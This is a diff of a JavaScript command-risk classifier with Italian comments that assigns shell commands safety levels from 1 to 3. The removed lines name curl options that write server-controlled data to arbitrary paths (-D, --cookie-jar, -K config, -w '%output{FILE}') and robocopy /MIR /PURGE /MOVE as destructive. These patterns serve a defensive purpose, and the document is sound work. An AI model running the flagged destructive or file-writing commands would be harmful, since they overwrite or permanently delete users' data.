-      // curl -D/--dump-header: scrive gli header (contenuto del server) in un
-      // percorso arbitrario → 3.
-      if (prog === 'curl' && CURL_DUMP_RE.test(trimmed)) return 3;
-      // curl -c/--cookie-jar, --etag-save, --trace/--trace-ascii, --stderr,
-      // --libcurl, --hsts, --alt-svc, --metalink: fanno atterrare su un percorso
-      // scelto dati influenzati dal server → 3.
-      if (prog === 'curl' && CURL_ACCESSORY_WRITE_RE.test(trimmed)) return 3;
-      // curl -w '%output{FILE}': il "formato di stampa" atterra su un file → 3.
-      if (prog === 'curl' && CURL_WRITE_OUT_FILE_RE.test(trimmed)) return 3;
-      // curl -K/--config: le opzioni (output compreso) arrivano da un file, quindi
-      // l'effetto non si legge nel comando → 3.
-      if (prog === 'curl' && CURL_CONFIG_RE.test(trimmed)) return 3;
-      // robocopy /MIR /PURGE (cancellano la destinazione) / /MOVE /MOV
-      // (cancellano la sorgente): distruzione permanente → 3.
-      if (prog === 'robocopy' && ROBOCOPY_DESTRUCTIVE_RE.test(trimmed)) return 3;
-      return DANGEROUS_FLAG_RE.test(trimmed) ? 3 : 2;
-    }
-
-    // Cmdlet PowerShell di sola lettura (`Get-ChildItem`, `Select-String`…): 1
-    // solo se supera anche i controlli strutturali (niente sottoespressioni,
-    // niente scriptblock che invoca). Where-Object/ForEach-Object NON passano di
-    // qui: da soli non filtrano niente, valgono solo dentro una pipeline.
-    // Passiamo `raw` (con le virgolette): segmentIsRead deve poter riconoscere i
-    // letterali quotati come inerti.
-    if (PS_READ.has(prog) && segmentIsRead(raw, false)) return 1;
-
-    return 3; // comando non riconosciuto → livello 3 di default
-  }
-
-  // Livello di sicurezza del comando: 1 | 2 | 3. Mai null: l'ignoto è 3.
-  function classify(cmd) {
-    if (typeof cmd !== 'string') return 3;
-    const trimmed = cmd.trim();
-    if (!trimmed) return 3;
-
-    // Sequenza pura di comandi (`&&`/`||`/`;`) → livello = massimo dei pezzi.
-    // Vale anche con UN SOLO pezzo: `git checkout .;` (separatore in coda, forma
-    // che la shell esegue identica a `git checkout .`) deve essere classificato
-    // sul comando vero, non sul token `.;` che non somiglia a nulla di noto.
-    const seq = splitSafeSequence(trimmed);
-    if (seq && seq.length) {
-      return seq.reduce((max, part) => Math.max(max, classifyOne(part)), 1);
-    }
-    // Pipeline di sole letture (`Get-ChildItem | Sort-Object | Select-Object
-    // -First 5`, `cat file | grep errore`) → livello 1: incanalare una lettura
-    // dentro un'altra lettura non produce niente che la prima non facesse già.
-    // Basta UN segmento non riconosciuto — o uno scriptblock che potrebbe
-    // invocare qualcosa — e si torna al 3 di prima.
-    const pipe = splitSafePipeline(trimmed);
-    if (pipe) return pipe.every((p) => segmentIsRead(p, true)) ? 1 : 3;
-
-    // Pipe / background / redirezioni / sostituzioni: non riconoscibili → 3.
-    if (!seq && CHAIN_RE.test(trimmed)) return 3;
-
-    return classifyOne(trimmed);
-  }
-
-  global.SN_CMD_CLASSIFY = { classify, programOf, subcommandOf };
+  global.SN_CMD_CLASSIFY = {
+    regoleInBreve,
+    gitConfigLancia,
+    // Per la sentinella che prova su ogni nome le forme che scrivono o eseguono: chi aggiunge un nome la deve aggiornare.
+    nomiDiLettura: () => ({ level1: [...LEVEL1], ps: [...PS_READ], git: [...GIT_READ] }),
+    // Per la sentinella che prova ogni segno interno scritto a mano.
+    segniInterni,
+    cancellaPerSempre, PROGRAMMI_RETE,
+    classify, classifyDetail, fuoriPerimetro, pulisciPercorso, diRete, privato, aperteDentro, programOf, subcommandOf, comeCmd,
+    uscitaDi: P.uscitaDi,
+    // Per la sentinella che tiene gli elenchi dell'uscita allineati a quelli del perimetro (#2987).
+    elenchiDellUscita: () => ({ soloNomi: [...P.SOLO_NOMI], lettori: [...P.LETTORI], elenchi: [...P.ELENCHI], cartella: [...P.STAMPANO_CARTELLA] }),
+  };
 })(typeof globalThis !== 'undefined' ? globalThis : self);
